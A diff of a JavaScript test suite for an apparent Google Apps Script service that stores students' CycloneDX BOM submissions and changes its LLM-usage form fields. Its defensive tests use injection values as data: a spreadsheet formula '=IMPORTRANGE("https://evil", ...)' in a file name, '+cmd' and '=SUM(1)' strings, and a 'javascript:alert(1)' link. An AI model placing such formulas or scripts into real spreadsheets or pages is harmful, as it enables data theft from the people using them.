@@ -28,7 +28,7 @@ async function payload({ group = 'BLUE_4', bytes = EXAMPLE, name = 'plant-monito
   return {
     clientId,
     group,
-    form: { change: 'First check.', producedBy: 'llm', llm: 'ChatGPT', llmVersion: 'GPT-5', link: 'https://chatgpt.com/share/abc-123', conversation: 'You: write a CycloneDX 1.7 BOM\nChatGPT: Here it is …', ...form },
+    form: { usedLlm: true, link: 'https://chatgpt.com/share/abc-123', conversation: 'You: write a CycloneDX 1.7 BOM\nChatGPT: Here it is …', ...form },
     file: await encodeFile(name, new Uint8Array(bytes), sha(bytes)),
     signed,
     notSigned: signed || result.stoppedAt ? (result.stoppedAt ? ['The file is not a valid JSON object, so it was not signed.'] : null) : null,
@@ -78,7 +78,7 @@ test('setup creates the folders and the index spreadsheet once', () => {
     ['Submissions', 'Demo', 'Groups'],
   );
   assert.equal(index[0].getSheetByName('Submissions').rows[0][0], 'Group');
-  assert.equal(index[0].getSheetByName('Submissions').rows[0].length, 22);
+  assert.equal(index[0].getSheetByName('Submissions').rows[0].length, 19);
   assert.equal(index[0].getSheetByName('Submissions').frozen, 1);
 });
 
@@ -87,7 +87,7 @@ test('doGet reports whether the service is ready', () => {
   const ctx = g.load();
   assert.equal(JSON.parse(ctx.doGet().getContent()).ready, false);
   ctx.setup();
-  assert.deepEqual(JSON.parse(ctx.doGet().getContent()), { ok: true, service: 'bomcheck-submissions', version: '3', ready: true });
+  assert.deepEqual(JSON.parse(ctx.doGet().getContent()), { ok: true, service: 'bomcheck-submissions', version: '4', ready: true });
 });
 
 test('a submission is stored as files in a per-group folder and as a row in the index', async () => {
@@ -108,31 +108,28 @@ test('a submission is stored as files in a per-group folder and as a row in the 
   const txt = (f) => at(f).toString('utf8');
   assert.deepEqual(
     stored.filter((k) => !k.endsWith('/')).map((k) => k.slice(folder.length)),
-    ['bom-original_plant-monitor.cdx.json', 'bom-signed.cdx.json', 'change.txt', 'conversation-link.txt', 'conversation.txt', 'group.txt', 'llm-version.txt', 'llm.txt', 'produced-by.txt', 'result-summary.txt', 'result.json', 'submission.json'],
+    ['bom-original_plant-monitor.cdx.json', 'bom-signed.cdx.json', 'conversation-link.txt', 'conversation.txt', 'group.txt', 'result-summary.txt', 'result.json', 'submission.json', 'used-llm.txt'],
     'one file per field of the form',
   );
   assert.equal(txt('group.txt'), 'BLUE_4');
   assert.ok(at('bom-original_plant-monitor.cdx.json').equals(EXAMPLE), 'the original file is stored byte for byte');
   assert.equal(txt('bom-signed.cdx.json'), p.signed.text);
-  assert.equal(txt('change.txt'), 'First check.');
-  assert.equal(txt('produced-by.txt'), 'LLM');
-  assert.equal(txt('llm.txt'), 'ChatGPT');
-  assert.equal(txt('llm-version.txt'), 'GPT-5');
+  assert.equal(txt('used-llm.txt'), 'yes');
   assert.equal(txt('conversation-link.txt'), 'https://chatgpt.com/share/abc-123');
   assert.equal(txt('conversation.txt'), p.form.conversation);
   assert.deepEqual(JSON.parse(txt('result.json')), JSON.parse(JSON.stringify(p.result)));
   assert.match(txt('result-summary.txt'), /^bomcheck result for BLUE_4, submission #1\nReceived: \d{4}-\d\d-\d\d \d\d:\d\d:\d\d \(Europe\/Rome\)\n\nFile: plant-monitor\.cdx\.json\n/);
   const record = JSON.parse(txt('submission.json'));
-  assert.equal(record.v, 2);
+  assert.equal(record.v, 3);
   assert.equal(record.group, 'BLUE_4');
   assert.equal(record.seq, 1);
   assert.equal(record.clientId, p.clientId);
-  assert.deepEqual(record.form, { change: 'First check.', producedBy: 'llm', llm: 'ChatGPT', llmVersion: 'GPT-5', link: 'https://chatgpt.com/share/abc-123', conversationChars: p.form.conversation.length });
+  assert.deepEqual(record.form, { usedLlm: true, link: 'https://chatgpt.com/share/abc-123', conversationChars: p.form.conversation.length });
   assert.equal(record.file.sha256, sha(EXAMPLE));
   assert.equal(record.file.storedAs, 'bom-original_plant-monitor.cdx.json');
   assert.equal(record.signed.sha256, p.signed.sha256);
   assert.deepEqual(record.tool.build, { commit: 'abc1234def', builtAt: '2026-12-15T10:00:00.000Z' });
-  assert.deepEqual(record.files, ['group.txt', 'bom-original_plant-monitor.cdx.json', 'bom-signed.cdx.json', 'change.txt', 'produced-by.txt', 'llm.txt', 'llm-version.txt', 'conversation-link.txt', 'conversation.txt', 'result.json', 'result-summary.txt', 'submission.json']);
+  assert.deepEqual(record.files, ['group.txt', 'bom-original_plant-monitor.cdx.json', 'bom-signed.cdx.json', 'used-llm.txt', 'conversation-link.txt', 'conversation.txt', 'result.json', 'result-summary.txt', 'submission.json']);
 
   const [row] = rows();
   assert.equal(rows().length, 1);
@@ -141,17 +138,15 @@ test('a submission is stored as files in a per-group folder and as a row in the 
   assert.equal(row[4], p.summary.compliant ? 'yes' : 'no');
   assert.equal(row[5], p.summary.compliance);
   assert.equal(row[6], p.summary.completeness);
-  assert.equal(row[7], 'LLM');
-  assert.equal(row[8], "'First check.");
-  assert.equal(row[9], "'ChatGPT");
-  assert.equal(row[10], "'GPT-5");
-  assert.equal(row[11], "'https://chatgpt.com/share/abc-123");
-  assert.equal(row[12], p.form.conversation.length);
-  assert.equal(row[15], `'${sha(EXAMPLE)}`);
-  assert.equal(row[16], 'yes');
-  assert.equal(row[20], "'abc1234def (2026-12-15T10:00:00.000Z)");
-  assert.match(row[21], /^=HYPERLINK\("https:\/\/drive\.google\.com\/drive\/folders\/id\d+","open"\)$/);
-  assert.equal(row.length, 22);
+  assert.equal(row[7], 'yes');
+  assert.equal(row[8], "'https://chatgpt.com/share/abc-123");
+  assert.equal(row[9], p.form.conversation.length);
+  assert.equal(row[10], "'plant-monitor.cdx.json");
+  assert.equal(row[12], `'${sha(EXAMPLE)}`);
+  assert.equal(row[13], 'yes');
+  assert.equal(row[17], "'abc1234def (2026-12-15T10:00:00.000Z)");
+  assert.match(row[18], /^=HYPERLINK\("https:\/\/drive\.google\.com\/drive\/folders\/id\d+","open"\)$/);
+  assert.equal(row.length, 19);
 });
 
 test('group IDs are matched ignoring case, spaces, hyphens and leading zeros', async () => {
@@ -172,7 +167,7 @@ test('an ID that is not in the Groups sheet is refused and nothing is stored', a
   const r = await post(await payload({ group: 'GREEN_7' }));
   assert.equal(r.ok, false);
   assert.equal(r.code, 'unknown-group');
-  assert.match(r.message, /"GREEN_7" is not a group ID of this course/);
+  assert.match(r.message, /^GREEN_7 is not a group of this course/);
   assert.equal(rows().length, 0);
   assert.equal(files(g, 'bomcheck submissions/GREEN_7').length, 0);
   // Adding the ID to the sheet is enough: no redeployment.
@@ -199,36 +194,31 @@ test('every DEMO_N is always accepted and kept apart from the study data', async
   assert.equal(notDemo.code, 'unknown-group', 'DEMO without a number is not a demo');
 });
 
-test('a version edited by hand stores no LLM field, even if the page sent some', async () => {
+test('without the LLM, no link or conversation is stored, even if the page sent some', async () => {
   const { g, post, rows } = service();
-  const r = await post(await payload({ form: { producedBy: 'manual', change: 'Fixed the hashes by hand because bomcheck flagged them.' } }));
+  const r = await post(await payload({ form: { usedLlm: false } }));
   assert.equal(r.ok, true, JSON.stringify(r));
   const stored = files(g, 'bomcheck submissions/BLUE_4/');
   const folder = stored.find((k) => k.endsWith('#001/'));
   const names = stored.filter((k) => k.startsWith(folder) && !k.endsWith('/')).map((k) => k.slice(folder.length));
-  assert.deepEqual(names.sort(), ['bom-original_plant-monitor.cdx.json', 'bom-signed.cdx.json', 'change.txt', 'group.txt', 'produced-by.txt', 'result-summary.txt', 'result.json', 'submission.json']);
-  assert.equal(g.tree()[folder + 'produced-by.txt'].toString(), 'by hand');
+  assert.deepEqual(names.sort(), ['bom-original_plant-monitor.cdx.json', 'bom-signed.cdx.json', 'group.txt', 'result-summary.txt', 'result.json', 'submission.json', 'used-llm.txt']);
+  assert.equal(g.tree()[folder + 'used-llm.txt'].toString(), 'no');
   const record = JSON.parse(g.tree()[folder + 'submission.json'].toString());
-  assert.deepEqual(record.form, { change: 'Fixed the hashes by hand because bomcheck flagged them.', producedBy: 'manual', llm: null, llmVersion: null, link: null, conversationChars: null });
+  assert.deepEqual(record.form, { usedLlm: false, link: null, conversationChars: null });
   const [row] = rows();
-  assert.equal(row[7], 'By hand');
-  assert.deepEqual(row.slice(9, 13), ['', '', '', '']);
+  assert.equal(row[7], 'no');
+  assert.deepEqual(row.slice(8, 10), ['', '']);
 });
 
-test('a version produced by the LLM needs the LLM, its version, the link and the conversation', async () => {
+test('with the LLM, the link and the conversation are required', async () => {
   const { post, rows } = service();
   for (const [form, re] of [
-    [{ llm: '' }, /which LLM you used/],
-    [{ llmVersion: '  ' }, /which version of the LLM/],
     [{ link: '' }, /link to the LLM conversation is missing/],
     [{ conversation: '  ' }, /conversation is missing/],
     [{ link: 'chatgpt.com/share/x' }, /must be a web address/],
     [{ link: 'javascript:alert(1)' }, /must be a web address/],
-    [{ change: '' }, /what you changed since your previous check and why/],
-    [{ producedBy: 'both' }, /by the LLM, or edited by hand/],
-    [{ producedBy: 'hasOwnProperty' }, /by the LLM, or edited by hand/],
-    [{ change: 'x'.repeat(1001) }, /longer than 1000/],
-    [{ llm: 'x'.repeat(101) }, /longer than 100/],
+    [{ usedLlm: 'yes' }, /whether you used the LLM/],
+    [{ usedLlm: undefined }, /whether you used the LLM/],
   ]) {
     const r = await post(await payload({ form }));
     assert.equal(r.ok, false, JSON.stringify(form));
@@ -236,7 +226,6 @@ test('a version produced by the LLM needs the LLM, its version, the link and the
     assert.match(r.message, re);
   }
   assert.equal(rows().length, 0);
-  assert.equal((await post(await payload({ form: { change: 'x'.repeat(1000) } }))).ok, true, '1000 characters are accepted');
 });
 
 test('size limits: 10 MB for the BOM, 10 MB for the conversation', async () => {
@@ -264,7 +253,7 @@ test('files that stop at stage 1 or 2 are stored too, without a signed copy', as
   assert.equal(b[3], '2 · not valid CycloneDX 1.7');
   assert.equal(a[4], '–');
   assert.equal(a[5], '');
-  assert.equal(a[16], 'no');
+  assert.equal(a[13], 'no');
   const stored = files(g, 'bomcheck submissions/BLUE_4/');
   assert.equal(stored.filter((k) => k.endsWith('bom-signed.cdx.json')).length, 0);
   assert.equal(stored.filter((k) => k.endsWith('bom-original_broken.json')).length, 1);
@@ -330,13 +319,14 @@ test('busy: the lock is not available, or the same submission is still being sav
   assert.equal(rows().length, 0);
 });
 
-test('text typed by students cannot become a spreadsheet formula', async () => {
+test('text from students cannot become a spreadsheet formula', async () => {
   const { post, rows } = service();
-  await post(await payload({ form: { change: '=IMPORTRANGE("https://evil", "A1")', llm: '+cmd', llmVersion: '@SUM(1)' } }));
-  const [row] = rows();
-  assert.equal(row[8], `'=IMPORTRANGE("https://evil", "A1")`);
-  assert.equal(row[9], "'+cmd");
-  assert.equal(row[10], "'@SUM(1)");
+  await post(await payload({ name: '=IMPORTRANGE("https://evil", "A1").json' }));
+  await post(await payload({ name: '+cmd.json', form: { link: 'https://x.org/=SUM(1)' } }));
+  const [a, b] = rows();
+  assert.equal(a[10], `'=IMPORTRANGE("https://evil", "A1").json`);
+  assert.equal(b[10], "'+cmd.json");
+  assert.equal(b[8], "'https://x.org/=SUM(1)");
 });
 
 test('damaged or foreign requests are refused with a clear code', async () => {
@@ -345,11 +335,12 @@ test('damaged or foreign requests are refused with a clear code', async () => {
   const bad = async (body) => post(null, body);
   assert.equal((await bad('not json')).code, 'invalid');
   assert.equal((await bad({ hello: 1 })).code, 'invalid');
+  assert.equal((await bad({ bomcheck: 'submission', v: 2, encoding: 'json', data: p })).code, 'outdated');
   const old = await bad({ bomcheck: 'submission', v: 1, encoding: 'json', data: p });
   assert.equal(old.code, 'outdated', 'a page from before this version is told to reload');
   assert.match(old.message, /Reload the page/);
-  assert.equal((await bad({ bomcheck: 'submission', v: 2, encoding: 'gzip+base64', data: '!!!' })).code, 'invalid');
-  assert.equal((await bad({ bomcheck: 'submission', v: 2, encoding: 'gzip+base64', data: 'aGVsbG8=' })).code, 'invalid');
+  assert.equal((await bad({ bomcheck: 'submission', v: 3, encoding: 'gzip+base64', data: '!!!' })).code, 'invalid');
+  assert.equal((await bad({ bomcheck: 'submission', v: 3, encoding: 'gzip+base64', data: 'aGVsbG8=' })).code, 'invalid');
   const wrongHash = { ...p, clientId: randomUUID(), file: { ...p.file, sha256: '0'.repeat(64) } };
   assert.match((await post(wrongHash)).message, /damaged on the way/);
   const wrongSigned = { ...p, clientId: randomUUID(), signed: { ...p.signed, text: p.signed.text + ' ' } };
@@ -365,7 +356,7 @@ test('a plain JSON envelope (browsers without compression) is accepted', async (
   const { g, post } = service();
   const p = await payload();
   p.file = { ...p.file, encoding: 'base64', data: EXAMPLE.toString('base64') };
-  const r = await post(p, { bomcheck: 'submission', v: 2, encoding: 'json', data: p });
+  const r = await post(p, { bomcheck: 'submission', v: 3, encoding: 'json', data: p });
   assert.equal(r.ok, true, JSON.stringify(r));
   const key = Object.keys(g.tree()).find((k) => k.endsWith('bom-original_plant-monitor.cdx.json'));
   assert.ok(g.tree()[key].equals(EXAMPLE));
@@ -384,12 +375,12 @@ test('unsafe file names are made safe; numbers keep counting past 999', async ()
 test('after an update of the script, the sheets get the new header row by themselves', async () => {
   const { post, index, ctx } = service();
   const sheet = index.getSheetByName('Submissions');
-  const oldHeader = ['Group', 'Submission', 'Received', 'Stage reached', 'Compliant', 'CISA compliance', 'Information completeness', 'Produced by', 'Change since previous check', 'LLM and model', 'Conversation link', 'Conversation (characters)', 'BOM file', 'BOM size (bytes)', 'BOM SHA-256', 'Signed by bomcheck', 'Signed BOM SHA-256', 'bomcheck version', 'Rules', 'Build', 'Folder'];
+  const oldHeader = ['Group', 'Submission', 'Received', 'Stage reached', 'Compliant', 'CISA compliance', 'Information completeness', 'Produced by', 'What changed and why', 'LLM', 'LLM version', 'Conversation link', 'Conversation (characters)', 'BOM file', 'BOM size (bytes)', 'BOM SHA-256', 'Signed by bomcheck', 'Signed BOM SHA-256', 'bomcheck version', 'Rules', 'Build', 'Folder'];
   sheet.rows[0] = [...oldHeader];
   index.getSheetByName('Demo').rows[0] = [...oldHeader];
   await post(await payload());
-  assert.equal(sheet.rows[0].length, 22);
-  assert.deepEqual(sheet.rows[0].slice(7, 13), ['Produced by', 'What changed and why', 'LLM', 'LLM version', 'Conversation link', 'Conversation (characters)']);
+  assert.deepEqual(sheet.rows[0].slice(0, 19), ['Group', 'Submission', 'Received', 'Stage reached', 'Compliant', 'CISA compliance', 'Information completeness', 'Used the LLM', 'Conversation link', 'Conversation (characters)', 'BOM file', 'BOM size (bytes)', 'BOM SHA-256', 'Signed by bomcheck', 'Signed BOM SHA-256', 'bomcheck version', 'Rules', 'Build', 'Folder']);
+  assert.deepEqual(sheet.rows[0].slice(19).filter(Boolean), [], 'titles of removed columns are cleared');
   ctx.setup();
-  assert.deepEqual(index.getSheetByName('Demo').rows[0], sheet.rows[0], 'setup refreshes the Demo sheet too');
+  assert.deepEqual(index.getSheetByName('Demo').rows[0].filter(Boolean), sheet.rows[0].filter(Boolean), 'setup refreshes the Demo sheet too');
 });
